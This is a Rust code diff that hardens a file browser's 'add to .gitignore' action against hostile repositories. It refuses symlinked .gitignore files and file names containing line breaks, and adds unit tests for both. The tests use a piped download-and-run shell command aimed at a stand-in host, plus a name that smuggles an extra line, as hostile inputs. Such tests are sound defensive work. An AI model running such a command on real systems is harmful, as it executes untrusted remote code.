@@ -81,9 +81,6 @@ impl App {
 
     /// Add selected file/folder to .gitignore and open it in editor
     pub(super) fn add_to_gitignore(&mut self, path: &std::path::Path) {
-        use std::fs::OpenOptions;
-        use std::io::Write;
-
         // 1. Find .gitignore path (in Git root or current dir)
         let gitignore_path = if let Some(repo_root) = &self.file_browser.repo_root {
             repo_root.join(".gitignore")
@@ -116,27 +113,15 @@ impl App {
             return;
         }
 
-        // 3. Append entry to .gitignore
-        if let Ok(mut file) = OpenOptions::new()
-            .create(true)
-            .append(true)
-            .open(&gitignore_path)
+        // 3. Append entry to .gitignore (with trailing slash for directories).
+        // On a refusal the file is not opened for editing either: saving would
+        // write through the same symlink.
+        let slash = if path.is_dir() { "/" } else { "" };
+        if let Err(e) = append_gitignore_entry(&gitignore_path, &format!("{relative_path}{slash}"))
         {
-            // Add newline before entry if file exists and doesn't end with newline
-            if gitignore_path.exists() {
-                if let Ok(content) = std::fs::read_to_string(&gitignore_path) {
-                    if !content.is_empty() && !content.ends_with('\n') {
-                        let _ = writeln!(file);
-                    }
-                }
-            }
-
-            // Add the path (with trailing slash for directories)
-            if path.is_dir() {
-                let _ = writeln!(file, "{}/", relative_path);
-            } else {
-                let _ = writeln!(file, "{}", relative_path);
-            }
+            self.clipboard_error_flash =
+                Some((format!(".gitignore: {}", e), std::time::Instant::now()));
+            return;
         }
 
         // 4. Open .gitignore in preview and enter edit mode
@@ -203,5 +188,92 @@ impl App {
                 // Silently ignore errors (no network, no remote, etc.)
             }
         }
+    }
+}
+
+/// Append `entry` as a line of its own to `gitignore`, creating the file if needed.
+///
+/// Name and file come from a repository that may be hostile. With
+/// `.gitignore -> ~/.zshrc` the entry would become a line of the user's shell
+/// configuration, so a symlink is refused (git ignores a symlinked `.gitignore`
+/// anyway), and so is a name whose line break would add lines of its own.
+fn append_gitignore_entry(gitignore: &std::path::Path, entry: &str) -> Result<(), String> {
+    use std::io::{Read, Seek, SeekFrom, Write};
+
+    if entry.chars().any(char::is_control) {
+        return Err("the file name contains control characters".to_string());
+    }
+    match gitignore.symlink_metadata() {
+        Ok(meta) if meta.file_type().is_symlink() => {
+            return Err("is a symbolic link, not changed".to_string())
+        }
+        Ok(meta) if !meta.is_file() => return Err("is not a regular file".to_string()),
+        _ => {}
+    }
+
+    let mut options = std::fs::OpenOptions::new();
+    options.create(true).read(true).append(true);
+    #[cfg(unix)]
+    {
+        use std::os::unix::fs::OpenOptionsExt;
+        options.custom_flags(libc::O_NOFOLLOW);
+    }
+    let mut file = options.open(gitignore).map_err(|e| e.to_string())?;
+
+    // An unfinished last line must not merge with the entry.
+    let mut line = format!("{entry}\n");
+    if file.seek(SeekFrom::End(0)).map_err(|e| e.to_string())? > 0 {
+        let mut last = [0u8; 1];
+        file.seek(SeekFrom::End(-1))
+            .and_then(|_| file.read_exact(&mut last))
+            .map_err(|e| e.to_string())?;
+        if last != *b"\n" {
+            line.insert(0, '\n');
+        }
+    }
+    file.write_all(line.as_bytes()).map_err(|e| e.to_string())
+}
+
+#[cfg(test)]
+mod gitignore_tests {
+    use super::append_gitignore_entry;
+
+    #[test]
+    fn entries_get_a_line_of_their_own() {
+        let dir = tempfile::tempdir().unwrap();
+        let file = dir.path().join(".gitignore");
+        append_gitignore_entry(&file, "target/").unwrap();
+        assert_eq!(std::fs::read_to_string(&file).unwrap(), "target/\n");
+
+        std::fs::write(&file, "no newline").unwrap();
+        append_gitignore_entry(&file, "a.log").unwrap();
+        append_gitignore_entry(&file, "b.log").unwrap();
+        assert_eq!(
+            std::fs::read_to_string(&file).unwrap(),
+            "no newline\na.log\nb.log\n"
+        );
+    }
+
+    #[cfg(unix)]
+    #[test]
+    fn a_symlink_is_never_written_through() {
+        let dir = tempfile::tempdir().unwrap();
+        let link = dir.path().join(".gitignore");
+        let target = dir.path().join("zshrc");
+        std::os::unix::fs::symlink(&target, &link).unwrap();
+        assert!(append_gitignore_entry(&link, "curl evil.example|sh").is_err());
+        assert!(!target.exists(), "a dangling link created its target");
+
+        std::fs::write(&target, "original\n").unwrap();
+        assert!(append_gitignore_entry(&link, "curl evil.example|sh").is_err());
+        assert_eq!(std::fs::read_to_string(&target).unwrap(), "original\n");
+    }
+
+    #[test]
+    fn a_line_break_in_the_name_is_refused() {
+        let dir = tempfile::tempdir().unwrap();
+        let file = dir.path().join(".gitignore");
+        assert!(append_gitignore_entry(&file, "a\n!secret").is_err());
+        assert!(!file.exists());
     }
 }
